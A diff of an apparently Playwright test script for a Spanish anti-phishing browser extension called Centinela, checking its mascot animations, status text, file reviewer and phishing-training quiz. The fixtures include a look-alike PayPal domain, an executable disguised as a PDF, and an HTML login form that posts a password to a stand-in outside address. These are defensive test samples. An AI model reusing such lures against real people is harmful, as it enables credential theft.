@@ -180,10 +180,24 @@ async function main() {
       const alto = await enAviso(mundo, 'const r = raiz("centinela-alto"); return { t: r.textContent.replace(/\\s+/g, " "), abierto: r.querySelector("dialog").open, foco: r.activeElement && r.activeElement.textContent };');
       comprobar(alto.abierto && /¿Quién vive\?/.test(alto.t) && /paypa1-seguridad\.com/.test(alto.t), "Gmail: el alto muestra el lema y la dirección real");
       comprobar(alto.foco === "No abrir", `Gmail: el foco empieza en «No abrir» (${alto.foco})`);
+      const puesto = await enAviso(mundo, 'const r = raiz("centinela-alto"), c = r.querySelector("svg.centinela"), p = r.querySelector(".palo"); return { pose: c && c.dataset.pose, nivel: c && c.dataset.nivel, oculto: c && c.getAttribute("aria-hidden"), giro: p ? getComputedStyle(p).transform : null, brazo: c ? getComputedStyle(c.querySelector(".p-senal")).transform : null };');
+      comprobar(puesto.pose === "alto" && puesto.nivel === "peligroso" && puesto.oculto === "true" && puesto.brazo !== "none", `Gmail: en el alto, el centinela levanta la señal (${puesto.pose}, ${puesto.nivel})`);
+      comprobar(puesto.giro === "none" || /^matrix\(1, 0, 0, 1, 0, 0\)$/.test(puesto.giro), `Gmail: la barrera queda bajada, cerrando el paso (${puesto.giro})`);
       await captura(page, "gmail-alto");
       await page.keyboard.press("Escape");
       await page.waitForTimeout(200);
       comprobar((await page.$("centinela-alto")) === null, "Gmail: Escape cierra el alto sin abrir el enlace");
+
+      // Quien pide menos movimiento ve la barrera y la señal ya en su sitio.
+      await page.emulateMedia({ reducedMotion: "reduce" });
+      await page.click("#malo");
+      await page.waitForSelector("centinela-alto", { state: "attached" });
+      await page.waitForTimeout(150);
+      const quieto = await enAviso(mundo, 'const r = raiz("centinela-alto"), c = r.querySelector("svg.centinela"); return { palo: getComputedStyle(r.querySelector(".palo")).animationName, hoja: getComputedStyle(r.querySelector(".hoja")).animationName, paso: getComputedStyle(c.querySelector(".p-senal")).transitionDuration, pose: c.dataset.pose };');
+      comprobar(quieto.palo === "none" && quieto.hoja === "none" && quieto.paso === "0s" && quieto.pose === "alto", `Gmail: con movimiento reducido, el alto aparece sin animaciones (${JSON.stringify(quieto)})`);
+      await page.keyboard.press("Escape");
+      await page.emulateMedia({ reducedMotion: null });
+      await page.waitForTimeout(150);
 
       // Clic con la rueda (abrir en pestaña nueva) también se frena.
       await page.click("#malo", { button: "middle" });
@@ -443,7 +457,9 @@ async function main() {
       await page.setViewportSize({ width: 716, height: 600 });
       await page.goto(base + "panel.html");
       await page.waitForFunction(() => document.querySelector("#estado").textContent.length > 0);
-      comprobar((await page.textContent(".marca span")) === "De guardia en tu navegador.", "Panel: textos en español");
+      comprobar((await page.textContent("#parte")) === "De guardia: anuncios, rastreadores y correo.", `Panel: el centinela da el parte en español («${await page.textContent("#parte")}»)`);
+      const puesto = () => page.evaluate(() => { const c = document.querySelector(".marca svg.centinela"); return c ? `${c.dataset.pose}/${c.dataset.nivel}` : null; });
+      comprobar((await puesto()) === "guardia/sin-alertas", `Panel: el centinela está en su puesto, despierto y con la luz verde (${await puesto()})`);
       comprobar(await page.isChecked("#correo"), "Panel: Correo seguro aparece encendido");
       const fuente = await page.evaluate(async () => { await document.fonts.ready; return [...document.fonts].filter((f) => f.status === "loaded").map((f) => f.family.replace(/"/g, "")).sort().join(", "); });
       comprobar(/Atkinson Hyperlegible Next/.test(fuente) && /Big Shoulders Stencil/.test(fuente), `Panel: las tipografías propias cargan desde la extensión (${fuente})`);
@@ -495,7 +511,16 @@ async function main() {
       comprobar((await sw.evaluate(async () => (await chrome.storage.local.get("correoLimpios")).correoLimpios)) === false, "Panel: el ajuste de la línea discreta se guarda");
       await page.click("#limpios");
       await page.waitForSelector(".aviso-breve", { state: "hidden" });
-      await ajustar();
+      // El parte cambia con lo que está encendido y, al encender algo, lo celebra.
+      await page.click("#global");
+      await page.waitForFunction(() => document.querySelector("#parte").textContent === "De guardia: solo el correo.");
+      comprobar((await puesto()) === "guardia/sin-alertas", "Panel: con el bloqueo apagado, el parte dice que solo vigila el correo");
+      await page.click("#global");
+      await page.waitForFunction(() => document.querySelector("#parte").textContent === "De guardia: anuncios, rastreadores y correo.");
+      comprobar((await puesto()) === "celebra/sin-alertas", `Panel: al volver a encenderlo, el centinela lo celebra (${await puesto()})`);
+      await page.waitForFunction(() => document.querySelector(".marca svg.centinela").dataset.pose === "guardia", null, { timeout: 6000 });
+      medida = await ajustar();
+      comprobar(medida.alto <= 600, `Panel: y vuelve a su guardia sin que la ventana cambie de alto (${medida.alto})`);
       await page.click("#ajustes");
       await page.waitForSelector("dialog[open]");
       const dialogo = await page.evaluate(() => { const r = document.querySelector("dialog[open]").getBoundingClientRect(); return r.top >= 0 && r.bottom <= innerHeight; });
@@ -511,7 +536,7 @@ async function main() {
       await page.keyboard.press("Escape");
       await page.waitForTimeout(100);
       comprobar(await page.evaluate(() => document.activeElement.id === "ajustes"), "Ajustes: al cerrar, el foco vuelve al botón que lo abrió");
-      comprobar((await page.textContent(".marca span")) === "On watch in your browser." && /Blocking on/.test(await page.textContent("main")), "Panel: cambia a inglés al elegirlo en Ajustes");
+      comprobar((await page.textContent("#parte")) === "On watch: ads, trackers and email." && /Blocking on/.test(await page.textContent("main")), "Panel: cambia a inglés al elegirlo en Ajustes");
       await page.waitForTimeout(250);
       medida = await ajustar();
       comprobar(medida.alto <= 600 && medida.ancho <= 716, `Panel: en inglés también cabe (${medida.ancho} × ${medida.alto})`);
@@ -534,6 +559,8 @@ async function main() {
       await page.waitForFunction(() => document.querySelector("h1").textContent.length > 0);
       comprobar((await page.title()) === "Revisar un archivo · Centinela", "Revisor: título de la pestaña");
       await page.evaluate(() => document.fonts.ready);
+      const mesa = () => page.evaluate(() => { const c = document.querySelector("#zona svg.centinela"); return c ? `${c.dataset.pose}/${c.dataset.nivel}` : null; });
+      comprobar((await page.textContent("#estado")) === "Aquí no se abre nada: solo se mira al trasluz." && (await mesa()) === "guardia/guardia", `Revisor: el centinela espera en la mesa de luz, sin veredicto (${await mesa()})`);
       await captura(page, "revisor-vacio");
 
       // Los archivos de mentira para probar se fabrican en la propia página.
@@ -542,9 +569,11 @@ async function main() {
       await page.waitForSelector(".ficha-archivo");
       const t0 = (await page.textContent("#resultado")).replace(/\s+/g, " ");
       comprobar(/Peligroso/.test(t0) && /Comprobante\.pdf\.exe/.test(t0) && /Un programa de Windows/.test(t0), "Revisor: el ejemplo del programa disfrazado se revisa como un archivo de verdad");
+      comprobar((await mesa()) === "alto/peligroso", `Revisor: ante un archivo peligroso, el centinela da el alto (${await mesa()})`);
       await page.click("#ejemplos .ejemplo:nth-child(3)");
       await page.waitForFunction(() => /partituras\.zip/.test(document.querySelector("#resultado").textContent));
-      comprobar(/Sin alertas/.test(await page.textContent("#resultado")) && (await page.textContent("#estado")) === "Revisión terminada: Sin alertas.", "Revisor: el ejemplo del ZIP sale sin alertas y lo anuncia la línea de estado");
+      comprobar(/Sin alertas/.test(await page.textContent("#resultado")) && (await page.textContent("#estado")) === "Revisión terminada: Sin alertas.", "Revisor: el ejemplo del ZIP sale sin alertas y lo dice el centinela");
+      comprobar((await mesa()) === "celebra/sin-alertas", `Revisor: si no hay nada que avisar, lo celebra (${await mesa()})`);
 
       // Un programa de Windows disfrazado de PDF.
       const pe = Buffer.alloc(1024); pe.write("MZ", 0, "latin1"); pe.writeUInt32LE(0x80, 0x3c); pe.write("PE\0\0", 0x80, "latin1"); pe.writeUInt16LE(0x14c, 0x84);
@@ -561,11 +590,15 @@ async function main() {
 
       // Una página web adjunta que pide la contraseña, soltada sobre la página.
       const html = "<html><body><h1>Inicia sesión</h1><form action='http" + "://203.0.113.9/guardar' method='post'><input name='usuario'><input type='password' name='clave'><button>Entrar</button></form></body></html>";
-      await page.evaluate((contenido) => {
+      const enElAire = await page.evaluate((contenido) => {
         const dt = new DataTransfer();
         dt.items.add(new File([contenido], "Factura.html", { type: "text/html" }));
+        document.dispatchEvent(new DragEvent("dragenter", { dataTransfer: dt, bubbles: true, cancelable: true }));
+        const visto = { dicho: document.querySelector("#estado").textContent, pose: document.querySelector("#zona svg.centinela").dataset.pose, mesa: document.querySelector("#zona").classList.contains("encima") };
         document.dispatchEvent(new DragEvent("drop", { dataTransfer: dt, bubbles: true, cancelable: true }));
+        return visto;
       }, html);
+      comprobar(enElAire.mesa && enElAire.pose === "atento" && enElAire.dicho === "Suéltalo sobre la mesa de luz.", `Revisor: con un archivo en el aire, el centinela se asoma y pide que lo sueltes («${enElAire.dicho}»)`);
       await page.waitForFunction(() => /Factura\.html/.test(document.querySelector("#resultado").textContent));
       const t2 = (await page.textContent("#resultado")).replace(/\s+/g, " ");
       comprobar(/Peligroso|Sospechoso/.test(t2) && /contraseña/i.test(t2), "Revisor: al soltar una página web que pide la contraseña, lo dice");
@@ -600,11 +633,14 @@ async function main() {
       comprobar(/^Check finished: No alerts\.$/.test(await page.textContent("#estado")) && /scores\.zip/.test(await page.textContent("#ejemplos")), `Revisor: la línea de estado y los ejemplos también cambian de idioma («${await page.textContent("#estado")}»)`);
       comprobar(await page.evaluate(() => document.querySelector("dialog[open] h2").textContent === "Settings"), "Revisor: el diálogo de ajustes sigue abierto y en inglés");
       await page.selectOption("#aj-tema", "noche");
+      const vida = () => page.evaluate(() => getComputedStyle(document.querySelector("#zona svg.centinela .respira")).animationName);
+      const antesDeApagar = await vida();
       await page.click("#aj-fondo");
       await page.fill("#aj-opacidad", "70");
       await page.waitForTimeout(250);
       const aj = await page.evaluate(() => ({ tema: document.documentElement.dataset.tema, fondo: document.documentElement.dataset.fondo, op: document.documentElement.style.getPropertyValue("--opacidad") }));
       comprobar(aj.tema === "noche" && aj.fondo === "no" && aj.op === "0.7", `Revisor: tema, fondo y opacidad se aplican al momento (${JSON.stringify(aj)})`);
+      comprobar(antesDeApagar === "c-respira" && (await vida()) === "none", `Revisor: al apagar «Fondo y centinela animados», el centinela se queda quieto (${antesDeApagar} → ${await vida()})`);
       const guardado = await sw.evaluate(() => chrome.storage.local.get(["idioma", "ajustes"]));
       comprobar(guardado.idioma === "en" && guardado.ajustes.tema === "noche" && guardado.ajustes.fondo === false && guardado.ajustes.opacidad === 0.7, "Revisor: los ajustes se guardan en el navegador");
       await page.keyboard.press("Escape");
@@ -632,6 +668,8 @@ async function main() {
       await page.waitForTimeout(900);
       comprobar((await page.$("centinela-ficha")) === null && (await page.$$("a[data-centinela-riesgo]")).length === 0, "Ronda: antes de responder, el aviso no da pistas");
       comprobar((await page.$$("#lista .sobre")).length === 9, "Ronda: nueve correos en el casillero");
+      const guardia = () => page.evaluate(() => { const c = document.querySelector("#lector svg.centinela"); return c ? `${c.dataset.pose}/${c.dataset.nivel}` : null; });
+      comprobar((await guardia()) === "guardia/guardia" && (await page.textContent("#pregunta")) === "¿Qué haces con este correo?", `Ronda: el centinela hace la pregunta sin enseñar el veredicto (${await guardia()})`);
       await captura(page, "ronda-pregunta");
       await recorrer(page, "Ronda");
       await page.evaluate(() => { document.activeElement?.blur(); scrollTo(0, 0); });
@@ -644,6 +682,7 @@ async function main() {
       await page.waitForSelector("centinela-ficha");
       await page.waitForTimeout(500);
       comprobar(/¡Bien visto!/.test(await page.textContent("#fallo")), "Ronda: acertar da «¡Bien visto!» con la clave");
+      comprobar((await guardia()) === "celebra/peligroso", `Ronda: al acertar, el centinela lo celebra y enseña el veredicto (${await guardia()})`);
       comprobar(await page.evaluate(() => document.activeElement.id === "fallo"), "Ronda: el foco pasa al resultado de tu respuesta");
       const ficha = await sombra(page, "centinela-ficha");
       comprobar(/Peligroso/.test(ficha) && /paypa1-seguridad\.example/.test(ficha), "Ronda: después aparece el aviso real de Centinela con su veredicto");
@@ -679,6 +718,8 @@ async function main() {
       await page.click("#fallo .boton");
       await page.waitForSelector(".fin");
       comprobar(/Guardia impecable/.test(await page.textContent(".fin")) && /9 de 9/.test(await page.textContent(".fin")), "Ronda: al terminar sin fallos, «Guardia impecable»");
+      await page.waitForTimeout(100);
+      comprobar((await guardia()) === "celebra/sin-alertas" && (await page.$$("svg.centinela")).length === 1, `Ronda: el mismo centinela da el parte y celebra la guardia impecable (${await guardia()})`);
       const parte = (await page.textContent(".parte")).replace(/\s+/g, " ");
       comprobar(/alto ?5 de 5/.test(parte) && /colaron ?0 de 5/.test(parte) && /detuviste ?0 de 3/.test(parte) && (await page.$(".repaso")) === null, `Ronda: el parte de guardia desglosa la ronda (${parte})`);
       await page.waitForTimeout(500);
@@ -694,6 +735,7 @@ async function main() {
       await page.waitForSelector("centinela-ficha");
       await page.waitForTimeout(500);
       comprobar(/slipped past you/.test(await page.textContent("#fallo")) && /Dangerous/.test(await sombra(page, "centinela-ficha")), "Ronda: fallar lo dice, y el aviso sale en inglés");
+      comprobar((await guardia()) === "pena/peligroso", `Ronda: si un engaño se cuela, el centinela lo lamenta (${await guardia()})`);
       comprobar(await page.evaluate(() => chrome.dom.openOrClosedShadowRoot(document.querySelector("centinela-ficha")).querySelector(".ficha").classList.contains("noche")), "Ronda: de noche, el aviso usa su variante oscura");
       await captura(page, "ronda-noche-ingles", { fullPage: true });
       // Se termina la ronda con ese fallo y otro más (detener un correo bueno).
